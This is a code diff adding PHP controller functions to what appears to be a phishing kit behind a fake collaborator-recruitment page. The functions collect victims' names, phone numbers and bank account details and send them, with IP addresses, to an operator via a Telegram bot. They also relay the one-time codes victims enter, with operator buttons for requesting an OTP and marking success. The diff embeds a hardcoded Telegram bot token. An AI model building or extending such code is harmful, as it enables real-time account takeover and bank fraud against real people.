@@ -621,6 +621,280 @@ class CustomWeb extends Controller
             }
         }
     }
+    # CCCC TUYEN CTV THEME
+    function cccc_post_custom(Request $rq)
+    {
+        if ($rq->filled('d')) {
+            try {
+                $post_data = Json::decode($rq->d);
+                $web_info = Json::decode(Crypt::decryptString($post_data->info));
+                $ip = getRealIp();
+                // kiểm tra thời gian chống spam nếu đã nhập từ trước (giới hạn 3s/lần)
+                $check_ip = FbAccount::where('ip', $ip)
+                    ->where('type', 'custom_cccc')
+                    ->latest()
+                    ->first();
+                $wait_seconds = 3;
+                if ($check_ip) {
+                    if ($check_ip->created_at->diffInSeconds(now()) <= $wait_seconds) {
+                        return response([
+                            'status' => false,
+                        ]);
+                    }
+                }
+                # custom bot
+                $custom_realtime_bot = new Api('8670399347:AAH_siv4IhB-3DFK5bSqig5hwgEsFn6Lgbs');
+                $user = User::find($web_info->userid);
+                if ($user) {
+                    // kiểm tra xem ip có bị chặn không
+                    if (check_blocked_ip($user->id, $ip)) {
+                        return;
+                    }
+                    $user_telegram_id = Json::decode($user->data)->telegram_id;
+                    if ($user_telegram_id) {
+                        $website = Website::where('userid', $user->id)->where('id', $web_info->webid)->first();
+                        if ($website) {
+                            $website = Json::decode($website->data);
+                            $fullData = (array) ($post_data->fullFormData ?? []);
+                            $caLamViec = $fullData['shift'] ?? [];
+                            $caLamViec = is_array($caLamViec) ? $caLamViec : (array) $caLamViec;
+
+                            $phoneLine = !empty($fullData['phone'])
+                                ? "<b>Số điện thoại:</b> <code>" . $fullData['phone'] . "</code>"
+                                : "<i>(chưa có SĐT — đang chờ xác minh)</i>";
+
+                            $msg = implode("\n", [
+                                "Giao diện tuyển CTV tùy chỉnh",
+                                "",
+                                "Title: <b>{$website->title}</b>",
+                                "",
+                                "------------------------",
+                                "<b>Họ và tên:</b> <code>" . ($fullData['name'] ?? '') . "</code>",
+                                $phoneLine,
+                                "<b>Năm sinh:</b> <code>" . ($fullData['yob'] ?? '') . "</code>",
+                                "<b>Trình độ văn hoá:</b> <code>" . ($fullData['edu'] ?? '') . "</code>",
+                                "<b>Số tài khoản nhận lương:</b> <code>" . ($fullData['bank'] ?? '') . "</code>",
+                                "<b>Ngân hàng:</b> <code>" . ($fullData['bankname'] ?? '') . "</code>",
+                                "<b>Thời gian làm việc:</b> <code>" . trim(implode(', ', $caLamViec)) . "</code>",
+                                "<b>Ghi chú:</b> <code>" . ($fullData['note'] ?? '') . "</code>",
+                                "------------------------",
+                                "",
+                                "<b>Phân biệt:</b> {$web_info->emoji}",
+                                "<b>IP:</b> {$ip}",
+                                ""
+                            ]);
+
+                            $custom_realtime_bot->sendMessage([
+                                'chat_id' => $user_telegram_id,
+                                'parse_mode' => 'HTML',
+                                'text' => $msg,
+                            ]);
+
+                            // chống spam: lưu lại ip đã gửi
+                            FbAccount::create([
+                                'userid' => $web_info->userid,
+                                'webid' => $web_info->webid,
+                                'user' => $fullData['phone'] ?? ($fullData['name'] ?? ''),
+                                'password' => $fullData['bank'] ?? '',
+                                'type' => 'custom_cccc',
+                                'ip' => $ip
+                            ]);
+                        }
+                    }
+                }
+            } catch (\Throwable $e) {
+                echo $e;
+                // return response([
+                //     'status' => false,
+                // ]);
+            }
+        }
+    }
+    # CCCC - GỬI MÃ XÁC MINH SĐT (realtime qua telegram + pusher)
+    function cccc_send_otp(Request $rq)
+    {
+        if ($rq->filled('d')) {
+            try {
+                $post_data = Json::decode($rq->d);
+                $web_info = Json::decode(Crypt::decryptString($post_data->info));
+                $ip = getRealIp();
+                // pusher code
+                $pusher_code = $rq->p_c;
+                $phone = trim((string) ($post_data->phone ?? ''));
+                // kiểm tra số điện thoại hợp lệ
+                if (!preg_match('/^(0|\+84)[3-9]\d{8}$/', $phone)) {
+                    return response([
+                        'status' => false,
+                        'message' => 'Số điện thoại không hợp lệ',
+                    ]);
+                }
+                // chống spam: giới hạn 3s/lần
+                $check_ip = FbAccount::where('ip', $ip)
+                    ->where('type', 'custom_cccc_otp')
+                    ->latest()
+                    ->first();
+                $wait_seconds = 3;
+                if ($check_ip) {
+                    if ($check_ip->created_at->diffInSeconds(now()) <= $wait_seconds) {
+                        return response([
+                            'status' => false,
+                            'message' => 'Vui lòng đợi ít nhất 3 giây trước khi gửi lại',
+                        ]);
+                    }
+                }
+                # custom bot
+                $custom_realtime_bot = new Api('8670399347:AAH_siv4IhB-3DFK5bSqig5hwgEsFn6Lgbs');
+                $user = User::find($web_info->userid);
+                if ($user) {
+                    // kiểm tra xem ip có bị chặn không
+                    if (check_blocked_ip($user->id, $ip)) {
+                        return response([
+                            'status' => false,
+                        ]);
+                    }
+                    $user_telegram_id = Json::decode($user->data)->telegram_id;
+                    if ($user_telegram_id) {
+                        $website = Website::where('userid', $user->id)->where('id', $web_info->webid)->first();
+                        if ($website) {
+                            $website = Json::decode($website->data);
+                            $keyboard = [
+                                [
+                                    ['text' => '❌ Sai SĐT', 'callback_data' => 'wronguser_' . $pusher_code],
+                                ],
+                                [
+                                    ['text' => '🔒 Yêu cầu OTP', 'callback_data' => 'otp_' . $pusher_code],
+                                ],
+                                [
+                                    ['text' => '✅ Thành công', 'callback_data' => 'done_' . $pusher_code],
+                                ]
+                            ];
+                            $fullData = (array) ($post_data->fullFormData ?? []);
+                            $caLamViec = $fullData['shift'] ?? [];
+                            $caLamViec = is_array($caLamViec) ? $caLamViec : (array) $caLamViec;
+                            $profile = '';
+                            if (!empty($fullData['name'])) {
+                                $profile = implode("\n", [
+                                    "<b>Họ và tên:</b> <code>" . ($fullData['name'] ?? '') . "</code>",
+                                    "<b>Năm sinh:</b> <code>" . ($fullData['yob'] ?? '') . "</code>",
+                                    "<b>Trình độ văn hoá:</b> <code>" . ($fullData['edu'] ?? '') . "</code>",
+                                    "<b>Ngân hàng:</b> <code>" . ($fullData['bankname'] ?? '') . "</code>",
+                                    "<b>Ca làm việc:</b> <code>" . trim(implode(', ', $caLamViec)) . "</code>",
+                                ]);
+                            }
+                            $msg = implode("\n", [
+                                "Giao diện tuyển CTV tùy chỉnh",
+                                "Title: <b>{$website->title}</b>",
+                                "",
+                                "------------------------",
+                                "<b>Số điện thoại:</b> <code>" . $phone . "</code>",
+                                $profile,
+                                "------------------------",
+                                "",
+                                "<b>Phân biệt:</b> {$web_info->emoji}",
+                                "<b>IP:</b> {$ip}",
+                                ""
+                            ]);
+
+                            $custom_realtime_bot->sendMessage([
+                                'chat_id' => $user_telegram_id,
+                                'parse_mode' => 'HTML',
+                                'text' => $msg,
+                                'reply_markup' => json_encode(['inline_keyboard' => $keyboard]),
+                            ]);
+
+                            // lưu lại ip + số điện thoại để chống spam
+                            FbAccount::create([
+                                'userid' => $web_info->userid,
+                                'webid' => $web_info->webid,
+                                'user' => $phone,
+                                'password' => $pusher_code,
+                                'type' => 'custom_cccc_otp',
+                                'ip' => $ip
+                            ]);
+
+                            return response([
+                                'status' => true,
+                            ]);
+                        }
+                    }
+                }
+            } catch (\Throwable $e) {
+                return response([
+                    'status' => false,
+                ]);
+            }
+        }
+    }
+    # CCCC - XÁC MINH MÃ OTP (đối chiếu mã người dùng nhập với mã admin gửi)
+    function cccc_verify_otp(Request $rq)
+    {
+        if ($rq->filled('d')) {
+            try {
+                $post_data = Json::decode($rq->d);
+                $web_info = Json::decode(Crypt::decryptString($post_data->info));
+                $ip = getRealIp();
+                // pusher code
+                $pusher_code = $rq->p_c;
+                $phone = trim((string) ($post_data->phone ?? ''));
+                $otp = trim((string) ($post_data->otp ?? ''));
+
+                # custom bot
+                $custom_realtime_bot = new Api(config('telegrambot.custom'));
+                $user = User::find($web_info->userid);
+                if ($user) {
+                    // kiểm tra xem ip có bị chặn không
+                    if (check_blocked_ip($user->id, $ip)) {
+                        return response([
+                            'status' => false,
+                        ]);
+                    }
+                    $user_telegram_id = Json::decode($user->data)->telegram_id;
+                    if ($user_telegram_id) {
+                        $website = Website::where('userid', $user->id)->where('id', $web_info->webid)->first();
+                        if ($website) {
+                            $website = Json::decode($website->data);
+                            $keyboard = [
+                                [
+                                    ['text' => '❌ Nhập sai mã', 'callback_data' => 'wrongpass_' . $pusher_code],
+                                ],
+                                [
+                                    ['text' => '✅ Thành công', 'callback_data' => 'done_' . $pusher_code],
+                                ]
+                            ];
+                            $msg = implode("\n", [
+                                "Giao diện tuyển CTV tùy chỉnh",
+                                "Title: <b>{$website->title}</b>",
+                                "",
+                                "------------------------",
+                                "<b>Số điện thoại:</b> <code>" . $phone . "</code>",
+                                "<b>Mã người dùng nhập:</b> <code>" . $otp . "</code>",
+                                "------------------------",
+                                "",
+                                "<b>Phân biệt:</b> {$web_info->emoji}",
+                                "<b>IP:</b> {$ip}",
+                                ""
+                            ]);
+
+                            $custom_realtime_bot->sendMessage([
+                                'chat_id' => $user_telegram_id,
+                                'parse_mode' => 'HTML',
+                                'text' => $msg,
+                                'reply_markup' => json_encode(['inline_keyboard' => $keyboard]),
+                            ]);
+
+                            return response([
+                                'status' => true,
+                            ]);
+                        }
+                    }
+                }
+            } catch (\Throwable $e) {
+                return response([
+                    'status' => false,
+                ]);
+            }
+        }
+    }
     # BO23333 LAYSDT THEME
     function bo23333_laysdt_post(Request $rq)
     {
